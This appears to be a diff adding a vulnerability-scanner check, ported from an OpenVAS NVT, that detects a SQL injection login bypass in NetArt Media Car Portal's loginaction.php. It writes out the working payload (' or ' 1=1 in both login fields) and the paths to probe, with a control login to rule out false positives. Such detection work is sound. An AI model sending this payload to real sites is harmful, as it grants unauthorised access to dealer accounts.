@@ -1,0 +1,122 @@
+# NetArt Media Car Portal — SQL injection authentication bypass in loginaction.php
+#
+# loginaction.php of NetArt Media Car Portal builds the dealer login query from the Email and Password fields
+# without escaping, so Email='or' 1=1 with Password='or' 1=1 logs in as the first dealer: the handler answers
+# with a redirect to DEALERS/index.php. A wrong login is redirected elsewhere. No CVE is assigned.
+#
+# Detection (QoD 75): index.php must be a 200 page with the ">Car Portal<" title and "netartmedia" (the gate),
+# then POST Email=%27or%27+1%3D1&Password=%27or%27+1%3D1 to <dir>/loginaction.php must answer a 3xx whose
+# Location header goes to DEALERS/index.php. A control POST with a random e-mail and password must answer a
+# 3xx whose Location does NOT go there, which rules out handlers that redirect every login to the dealer area
+# (an unanswered control withholds the finding).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_nam_carportal_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the wrong-login control, and the Location header is read as a header.
+uid: 3b9d4f60-1e72-4a85-8c07-f52a6d18e9b3
+name: "NetArt Media Car Portal loginaction.php SQL injection authentication bypass"
+description: |
+  Detects the SQL injection authentication bypass in the dealer login (loginaction.php) of NetArt Media Car
+  Portal.
+
+  The test checks that index.php is a Car Portal page, posts the e-mail ' or ' 1=1 with the password
+  ' or ' 1=1 and reports the finding when the handler redirects to DEALERS/index.php, the dealer area. A
+  control login with a random e-mail and password must be redirected somewhere else, which rules out
+  handlers that send every login to that page.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [netartmedia, car-portal, sqli, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ u: "noctis" + rand_hex(4) + "%40example.com", p: "noctis" + rand_hex(6) }
+    store_as: q
+
+  - id: init-base
+    action: set_var
+    var_name: base
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/autoportal1", "/carportal", "", "/car_portal"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, headers: {}}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, headers: {}}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: landing
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: base
+
+  - id: inj
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/loginaction.php"
+    condition: 'base.status == 200 && type_of(base.body) == "string" && stridx(base.body, "\">Car Portal<") >= 0 && stridx(base.body, "netartmedia") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "Email=%27or%27+1%3D1&Password=%27or%27+1%3D1"
+    store_as: inj
+
+  - id: ctl
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/loginaction.php"
+    condition: 'inj.status >= 300 && inj.status < 400 && type_of(inj.headers["location"]) == "string" && ereg("DEALERS/index\\.php", inj.headers["location"])'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "Email={{q.u}}&Password={{q.p}}"
+    store_as: ctl
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'inj.status >= 300 && inj.status < 400 && ctl.status >= 300 && ctl.status < 400 && type_of(inj.headers["location"]) == "string" && type_of(ctl.headers["location"]) == "string"'
+    code: |
+      #{ ok: ereg("DEALERS/index\\.php", inj.headers["location"]) && !ereg("DEALERS/index\\.php", ctl.headers["location"]) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "NetArt Media Car Portal loginaction.php SQL injection authentication bypass"
+        description: "The dealer login of this NetArt Media Car Portal redirected the e-mail ' or ' 1=1 with the password ' or ' 1=1 to DEALERS/index.php, while a random login was redirected elsewhere: the credentials are inserted into the login query without escaping, so anyone can log in to the dealer area."
+        remediation: "Remove the software or restrict loginaction.php to a trusted network, and escape the login parameters."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{adir}}/loginaction.php with the injected login was redirected to DEALERS/index.php on port {{port}}; a random login was not"
+      stop: true
